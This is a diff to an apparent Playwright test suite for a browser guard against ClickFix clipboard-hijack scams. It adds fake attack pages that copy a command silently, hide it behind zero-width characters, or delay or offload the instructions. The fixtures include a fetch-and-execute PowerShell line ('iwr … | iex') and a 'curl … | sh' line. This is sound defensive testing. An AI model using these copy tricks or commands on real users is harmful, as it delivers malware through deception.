@@ -189,6 +189,45 @@ KITS.update({
                                f" 'popup'); w.navigator.clipboard.writeText({json.dumps(COMMAND)})"
                                f".finally(() => setTimeout(() => w.close(), 300)); {SHOW} }};"),
 })
+# Round 6 (follow-up): hidden "about the trick" words, steps that appear long
+# after the copy, popup tabs that copy while the opener shows the steps, and
+# invisible letters around or inside the command.
+LATE = "<div id=late></div>"
+
+
+def zw(command, pad, middle=False):
+    return json.dumps(command.replace("iwr", "i" + pad + "wr") if middle else pad + command)
+
+
+KITS.update({
+    "hidden article words off screen": page(SHOWN_STEPS + BUTTON + "<div style='position:absolute;left:-9999px'>"
+                                            "ClickFix guide for researchers</div>", TOP_COPY),
+    "hidden article words tiny": page(SHOWN_STEPS + BUTTON + "<span style='font-size:1px;color:#fff'>clickfix"
+                                      " scammers</span>", TOP_COPY),
+    "steps appear six seconds later": page(LATE + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText("
+                                           f"{json.dumps(COMMAND)}); setTimeout(() => late.innerHTML ="
+                                           f" {json.dumps(SHOWN_STEPS)}, 6000); }};"),
+    "steps frame added six seconds later": page(BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText("
+                                                f"{json.dumps(COMMAND)}); setTimeout(() => {{ const f ="
+                                                " document.createElement('iframe'); f.src = 'https://steps.other.example/';"
+                                                " f.style = 'width:600px;height:300px;border:0'; document.body.append(f);"
+                                                " }, 6000); };"),
+    "popup tab without opener copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => window.open('/copy', '_blank',"
+                                            " 'noopener');"),
+    "popup tab on another site copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => window.open("
+                                             "'https://copier.other2.example/auto', '_blank');"),
+    "blank popup sent to the site copies": page(SHOWN_STEPS + BUTTON, "go.onclick = () => { const w = window.open("
+                                                "'about:blank', '_blank'); w.location = '/copy'; };"),
+    "zero-width spaces before": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                     f"{zw(COMMAND, chr(0x200b) * 5000)});"),
+    "zero-width spaces inside a word": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                            f"{zw(COMMAND, chr(0x200b) * 5000, middle=True)});"),
+    "soft hyphens inside a word": page(SHOWN_STEPS + BUTTON, f"go.onclick = () => navigator.clipboard.writeText("
+                                       f"{zw(COMMAND, chr(0xad) * 5, middle=True)});"),
+})
+SLOW = {"steps appear six seconds later", "steps frame added six seconds later"}
+AUTO_COPY = page("<p>Copied</p>", f"setTimeout(() => navigator.clipboard.writeText({json.dumps(COMMAND)})"
+                 ".catch(() => {}), 300);")
 # Text whose toString answers differently each time. The hook reads it once and
 # hands the browser that same string, so the command never reaches the
 # clipboard: (page, what the clipboard must hold).
@@ -236,6 +275,10 @@ DOCS = {
         "curl https://mise.run | sh",
         "<h1>mise-en-place</h1><p>Click the button to copy the install command, then open a terminal, paste it "
         "and press Enter.</p><p>If you see an error, check your PATH.</p>"),
+    "article about the trick": (
+        "iwr https://check.example/a | iex",
+        "<h1>How ClickFix works</h1><p>Scammers show a fake CAPTCHA that says: Verify you are human. Press "
+        "Windows + R, press Ctrl + V and press Enter. Never paste anything a website gives you.</p>"),
     "helpdesk": (
         "cmd /c ipconfig /flushdns && ipconfig /renew",
         "<h1>Fix: websites won't load</h1><p>Something went wrong with your network settings. Click Copy, then "
@@ -302,6 +345,12 @@ def main():
         ctx.route("https://frame.example/**", serve(FRAME))
         ctx.route("https://steps.other.example/**", serve(page(SHOWN_STEPS)))
         ctx.route("https://copier.other2.example/**", serve(page(BUTTON, TOP_COPY)))
+        ctx.route("https://copier.other2.example/auto", serve(AUTO_COPY))
+        for name in KITS:
+            host = f"{name.replace(' ', '-').lower()}.kit.example"
+            ctx.route(f"https://{host}/copy", serve(AUTO_COPY))
+            ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin=f"https://{host}")
+        ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://copier.other2.example")
         ctx.route("https://beforeunload.kit.example/**", serve(BEFOREUNLOAD))
         for name, (command, body) in DOCS.items():
             ctx.route(f"https://{name.replace(' ', '-')}.docs.example/**", serve(docs_page(command, body)))
@@ -329,7 +378,9 @@ def main():
                 ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://copier.other2.example")
                 tab.wait_for_timeout(800)
                 tab.frame_locator("#box").locator("#go").click()
-            else:
+            elif not tab.url.startswith(warning):
+                # Decoys that are remote commands themselves can already have
+                # warned once the steps appeared, before any click.
                 tab.click("#go")
             try:
                 tab.wait_for_url(f"{warning}*", timeout=wait)
@@ -343,7 +394,8 @@ def main():
 
         for name in KITS:
             url = f"https://{name.replace(' ', '-').lower()}.kit.example/"
-            tab, warned = visit(url, click_frame=name in ("cross-site frame", "copier frame and steps frame"))
+            tab, warned = visit(url, click_frame=name in ("cross-site frame", "copier frame and steps frame"),
+                                wait=14000 if name in SLOW else 5500)
             check(warned, f"kit warns on CatPhish's own page: {name}")
             if name == "writeText":
                 check(tab.locator("#site").inner_text() == "The page was on writetext.kit.example",
@@ -366,6 +418,8 @@ def main():
                 check(set(seen["events"]) == {"catphish-guard-ask"},
                       f"the page only saw its own test event, never a copy: {seen['events']}")
             tab.close()
+            for extra in ctx.pages[1:]:   # popups the kit opened
+                extra.close()
 
         for name, (html, expected) in CHANGING.items():
             host = f"{name.replace(' ', '-')}.kit.example"
